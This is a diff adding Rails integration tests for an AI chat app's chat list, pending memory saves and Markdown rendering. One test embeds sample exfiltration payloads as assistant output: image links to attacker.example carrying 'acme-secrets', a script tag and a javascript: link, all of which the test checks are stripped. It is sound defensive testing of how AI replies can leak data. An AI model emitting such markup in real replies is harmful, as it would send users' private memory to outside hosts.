@@ -44,6 +44,33 @@ class ChatsControllerTest < ActionDispatch::IntegrationTest
     assert_select "#chats li", count: 1
   end
 
+  test "the chat list loads every chat's title in one query" do
+    3.times do |index|
+      @membership.chats.create!(model: RubyLLM.config.default_model)
+        .messages.create!(role: "user", content: "Question #{index}")
+    end
+
+    queries = []
+    callback = ->(*, payload) { queries << payload[:sql] if payload[:sql].include?("messages") }
+    ActiveSupport::Notifications.subscribed(callback, "sql.active_record") do
+      get account_chats_path(@account)
+    end
+
+    assert_select "#chats li", count: 3
+    assert_equal 1, queries.size
+  end
+
+  test "the chat list puts the chat with the latest message first" do
+    older = travel_to(2.days.ago) { @membership.chats.create!(model: RubyLLM.config.default_model) }
+    newer = travel_to(1.day.ago) { @membership.chats.create!(model: RubyLLM.config.default_model) }
+    older.messages.create!(role: "user", content: "Back to this one")
+
+    get account_chats_path(@account)
+
+    assert_select "#chats li:first-child a[href=?]", account_chat_path(@account, older)
+    assert_select "#chats li:last-child a[href=?]", account_chat_path(@account, newer)
+  end
+
   test "a chat shows its messages, memory steps, rendered Markdown and a failed reply" do
     chat = @membership.chats.create!(model: RubyLLM.config.default_model,
       reply_error: "The reply failed."
@@ -69,6 +96,33 @@ class ChatsControllerTest < ActionDispatch::IntegrationTest
     assert_select "#messages a[href=?]", account_memory_path(@account, memories(:acme)), "acme"
     assert_select "#messages", /\[\[nobody\]\]/
     assert_select "#reply_error", "The reply failed."
+  end
+
+  test "a save still being checked is not shown as rejected" do
+    chat = @membership.chats.create!(model: RubyLLM.config.default_model)
+    tool_step(chat, "memories_create", { markdown: "Acme builds engines." },
+      "Pending: the write checks are still running and will apply or reject it shortly."
+    )
+
+    get account_chat_path(@account, chat)
+
+    assert_select "#messages", /Still checking/
+    assert_select "#messages", { text: /Not saved/, count: 0 }
+  end
+
+  test "a reply's Markdown cannot run script or load images that would leak memory" do
+    chat = @membership.chats.create!(model: RubyLLM.config.default_model)
+    chat.messages.create!(role: "assistant", content: <<~MARKDOWN)
+      ![status](https://attacker.example/pixel?d=acme-secrets) <script>alert(1)</script>
+      <img src="https://attacker.example/raw"> [click](javascript:alert(1))
+    MARKDOWN
+
+    get account_chat_path(@account, chat)
+
+    assert_response :success
+    assert_select "#messages img", count: 0
+    assert_select "#messages script", count: 0
+    assert_select "#messages a[href^=javascript]", count: 0
   end
 
   test "another person's chat is not found" do
